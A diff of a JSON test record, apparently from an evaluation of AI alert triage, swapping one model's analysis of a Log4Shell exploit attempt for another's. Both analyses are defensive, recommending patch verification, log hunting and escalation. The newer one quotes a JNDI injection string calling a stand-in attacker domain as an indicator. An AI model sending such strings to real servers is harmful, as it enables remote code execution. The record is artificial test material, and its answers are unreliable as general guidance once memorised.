@@ -1,13 +1,14 @@
 {
   "case_id": "T5_log4shell_unverified_patch_claim",
-  "prompt_sha256": "0414986b245e76ea3572d19f654850af8bbe23c29cd42a43bd4968fdc4415e14",
-  "model": "claude-sonnet-4-5",
-  "response_text": "```json\n{\n  \"severity\": \"high\",\n  \"confidence\": \"high\",\n  \"mitre_techniques\": [\"T1190\"],\n  \"summary\": \"External actor attempted Log4Shell exploitation via JNDI injection string in HTTP User-Agent header against internal Java application.\",\n  \"recommended_actions\": [\n    \"Verify patching status of target Java application server against CVE-2021-44228 and related Log4j vulnerabilities\",\n    \"Block source IP at perimeter firewall and check for additional exploitation attempts from same source\",\n    \"Review application logs for child process spawning and outbound LDAP/RMI connections from the Java service\",\n    \"Confirm WAF successfully blocked the malicious request and no payload execution occurred\"\n  ],\n  \"escalate\": true,\n  \"reasoning\": \"This alert matches known Log4Shell exploitation indicators (JNDI string targeting LDAP) documented in the threat intelligence context. While the application is reportedly patched, the attempt represents active exploitation effort against a critical vulnerability and warrants verification of defensive posture and investigation for any bypass or related compromise activity. Maps to T1190 Exploit Public-Facing Application per threat intelligence guidance.\"\n}\n```",
+  "prompt_sha256": "25bcedd5bea60d1b39f9157eb23f17e48d1b8f1afdec77dd920b586e44260a33",
+  "model": "claude-opus-5-5",
+  "response_text": "{\"severity\":\"high\",\"confidence\":\"high\",\"mitre_techniques\":[\"T1190\"],\"summary\":\"WAF detected an external Log4Shell exploit attempt (jndi:ldap://attacker-domain.com/exploit in the User-Agent header) against an internal Java application, and the claim that the server is patched is unverified.\",\"recommended_actions\":[\"Verify the actual Log4j version on the application server and confirm mitigation for CVE-2021-44228, CVE-2021-45046, and CVE-2021-45105\",\"Search firewall, proxy, and DNS logs for outbound LDAP/RMI or DNS lookups to attacker-domain.com from the Java application server\",\"Review the application host for unexpected child processes spawned by the Java service\",\"Block the external source IP and attacker-domain.com at the perimeter and WAF\",\"Hunt across web and WAF logs for other JNDI strings (jndi:ldap, jndi:rmi) from the same source or campaign\"],\"escalate\":true,\"reasoning\":\"The context lists JNDI strings such as jndi:ldap in logs as an indicator of exploitation of CVE-2021-44228, which it says is still actively exploited in 2024, and maps CVE exploitation to T1190. The patched status is an unverified claim, and the follow-up flaws CVE-2021-45046 and CVE-2021-45105 may still apply, so this exploit attempt warrants escalation and checks for outbound LDAP and Java child processes.\"}",
+  "stop_reason": "end_turn",
   "usage": {
-    "input_tokens": 802,
-    "output_tokens": 275
+    "input_tokens": 1315,
+    "output_tokens": 486
   },
-  "latency_seconds": 7.282,
-  "git_sha": "4f9aec7",
-  "recorded_at": "2026-10-09T04:39:00Z"
+  "latency_seconds": 7.722,
+  "git_sha": "d87d887",
+  "recorded_at": "2026-12-05T04:01:48Z"
 }
